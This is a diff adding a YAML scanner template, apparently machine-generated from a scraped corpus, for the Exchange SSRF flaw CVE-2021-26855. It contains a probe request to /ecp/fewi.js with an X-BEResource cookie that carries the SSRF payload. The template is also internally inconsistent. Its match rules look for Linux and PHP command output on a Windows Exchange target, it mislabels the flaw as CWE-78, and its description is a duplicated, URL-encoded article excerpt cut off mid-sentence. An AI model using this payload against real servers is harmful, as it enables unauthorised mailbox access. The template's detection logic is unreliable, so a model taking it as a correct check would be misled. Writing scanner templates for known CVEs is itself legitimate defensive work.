@@ -1,0 +1,118 @@
+Id:
+VulnIde: 'vuln-Tss-6264'
+Name: 'CVE-2021-26855：Exchange SSRF 致 RCE 复现'
+CVEId: 'CVE-2021-26855'
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: '/ecp/fewi.js'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/88.0.4324.190 Safari/537.36
+      Accept: */*
+      Cookie: X-BEResource=WIN-UNQPITL7FNS(此处是你的目标主机名)/autodiscover/autodiscover.xml?a=~1942062522;
+      Content-Type: text/xml
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=0(root)
+      uid=33(www-data)
+      root:x:0:0
+      root:!:0:0
+      total  
+      <li>total
+      directory listing
+      phpinfo()
+      PHP Version
+      HELLO_RCE
+       System.Runtime
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】CVE-2021-26855：Exchange SSRF 致 RCE 复现
+  
+  【复现要点（语料节选）】
+  %3Cblockquote%3E
+  %3Cp%3E本文由 %3Ca href="http://ksria.com/simpread/"%3E简悦 SimpRead%3C/a%3E 转码， 原文地址 %3Ca href="https://mp.weixin.qq.com/s/PDU5jeBST1IzffaWUQ3TQQ"%3Emp.weixin.qq.com%3C/a%3E%3C/p%3E
+  %3C/blockquote%3E
+  %3Cp%3E%3Cstrong%3E上方蓝色字体关注我们，一起学安全！%3C/strong%3E%3C/p%3E
+  %3Cp%3E**作者：%3Cstrong%3E%3Cstrong%3Edaxi0ng%3C/strong%3E%3C/strong%3E@Timeline Sec%3Cbr%3E
+  **%3C/p%3E
+  %3Cp%3E%3Cstrong%3E本文字数：1909%3C/strong%3E%3C/p%3E
+  %3Cp%3E**阅读时长：6～8min%3Cbr%3E
+  作者博客：daxi0ng.com%3Cbr%3E
+  **%3C/p%3E
+  %3Cp%3E%3Cstrong%3E声明：请勿用作违法用途，否则后果自负%3C/strong%3E%3C/p%3E
+  %3Cp%3E%3Cstrong%3E0x01 简介%3C/strong%3E%3C/p%3E
+  %3Cp%3EExchange Server 是微软公司的是一套电子邮件服务组件，是个消息与协作系统，主要提供包括从电子邮件、会议安排、团体日程管理、任务管理、文档管理、实时会议和工作流等协作应用。%3C/p%3E
+  %3Cp%3E%3Cstrong%3E0x02 漏洞概述%3C/strong%3E%3C/p%3E
+  %3Cp%3E%3Cstrong%3E编号：CVE-2021-26855%3C/strong%3E%3C/p%3E
+  %3Cp%3E该漏洞是 Exchange 中的服务端请求伪造漏洞（SSRF），利用此漏洞的攻击者能够发送任意 HTTP 请求并绕过 Exchange Server 身份验证，远程未授权的攻击者可以利用该漏洞以进行内网探测，并可以用于窃取用户邮箱的全部内容。%3C/p%3E
+  %3Cp%3E危害：该漏洞是 Exchange 中的服务端请求伪造漏洞（SSRF），利用此漏洞的攻击者能够发送任意 HTTP 请求并绕过 Exchange Server 身份验证，远程未授权的攻击者可以利用该漏洞以进行内网探测，并可以用于窃取用户邮箱的全部内容。%3C/p%3E
+  %3Cp%3E%3Cstrong%3E编号：CVE-2021-26857%3C/strong%3E%3C/p%3E
+  %3Cp%3E该漏洞是 Unified Messaging 服务中的不安全的反序列化漏洞。利用该漏洞，攻击者
+  
+  【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+  【语料来源】xsssql（xsssql/aid-12292）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=112292
+  https://mp.weixin.qq.com/s/PDU5jeBST1IzffaWUQ3TQQ
+  https://www.microsoft.com/en-us/download/details.aspx?id=30679
+  https://github.com/mai-lang-chai/Middleware-Vulnerability-detection/blob/master/Exchange/CVE-2021-26855
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: CVE-2021-26855：Exchange SSRF 致 RCE 复现
+    Description: |
+      【语料描述】CVE-2021-26855：Exchange SSRF 致 RCE 复现
+      
+      【复现要点（语料节选）】
+      %3Cblockquote%3E
+      %3Cp%3E本文由 %3Ca href="http://ksria.com/simpread/"%3E简悦 SimpRead%3C/a%3E 转码， 原文地址 %3Ca href="https://mp.weixin.qq.com/s/PDU5jeBST1IzffaWUQ3TQQ"%3Emp.weixin.qq.com%3C/a%3E%3C/p%3E
+      %3C/blockquote%3E
+      %3Cp%3E%3Cstrong%3E上方蓝色字体关注我们，一起学安全！%3C/strong%3E%3C/p%3E
+      %3Cp%3E**作者：%3Cstrong%3E%3Cstrong%3Edaxi0ng%3C/strong%3E%3C/strong%3E@Timeline Sec%3Cbr%3E
+      **%3C/p%3E
+      %3Cp%3E%3Cstrong%3E本文字数：1909%3C/strong%3E%3C/p%3E
+      %3Cp%3E**阅读时长：6～8min%3Cbr%3E
+      作者博客：daxi0ng.com%3Cbr%3E
+      **%3C/p%3E
+      %3Cp%3E%3Cstrong%3E声明：请勿用作违法用途，否则后果自负%3C/strong%3E%3C/p%3E
+      %3Cp%3E%3Cstrong%3E0x01 简介%3C/strong%3E%3C/p%3E
+      %3Cp%3EExchange Server 是微软公司的是一套电子邮件服务组件，是个消息与协作系统，主要提供包括从电子邮件、会议安排、团体日程管理、任务管理、文档管理、实时会议和工作流等协作应用。%3C/p%3E
+      %3Cp%3E%3Cstrong%3E0x02 漏洞概述%3C/strong%3E%3C/p%3E
+      %3Cp%3E%3Cstrong%3E编号：CVE-2021-26855%3C/strong%3E%3C/p%3E
+      %3Cp%3E该漏洞是 Exchange 中的服务端请求伪造漏洞（SSRF），利用此漏洞的攻击者能够发送任意 HTTP 请求并绕过 Exchange Server 身份验证，远程未授权的攻击者可以利用该漏洞以进行内网探测，并可以用于窃取用户邮箱的全部内容。%3C/p%3E
+      %3Cp%3E危害：该漏洞是 Exchange 中的服务端请求伪造漏洞（SSRF），利用此漏洞的攻击者能够发送任意 HTTP 请求并绕过 Exchange Server 身份验证，远程未授权的攻击者可以利用该漏洞以进行内网探测，并可以用于窃取用户邮箱的全部内容。%3C/p%3E
+      %3Cp%3E%3Cstrong%3E编号：CVE-2021-26857%3C/strong%3E%3C/p%3E
+      %3Cp%3E该漏洞是 Unified Messaging 服务中的不安全的反序列化漏洞。利用该漏洞，攻击者
+      
+      【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+      【语料来源】xsssql（xsssql/aid-12292）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Remote Code Execution (xsssql aid-12292)
+    Description: |
+      [Corpus] Remote Code Execution in the component described by the article (aid-12292). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
